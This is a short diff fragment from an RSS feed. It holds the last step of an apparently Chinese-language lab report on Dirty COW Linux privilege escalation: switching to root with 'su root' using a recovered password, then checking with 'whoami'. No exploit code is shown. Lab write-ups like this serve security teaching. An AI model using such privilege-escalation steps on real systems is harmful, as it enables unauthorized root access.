+<p>使用<code>su root</code>命令切换为root用户，输入得到的root密码，提权成功</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">su root
+</span></span><span class="line"><span class="cl">whoami
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a237e34f89c8.webp">
+        <img src="/images/security/sec-a237e34f89c8.webp"
+             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 18"
+             
+             loading="lazy" decoding="async" width="553" height="255"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
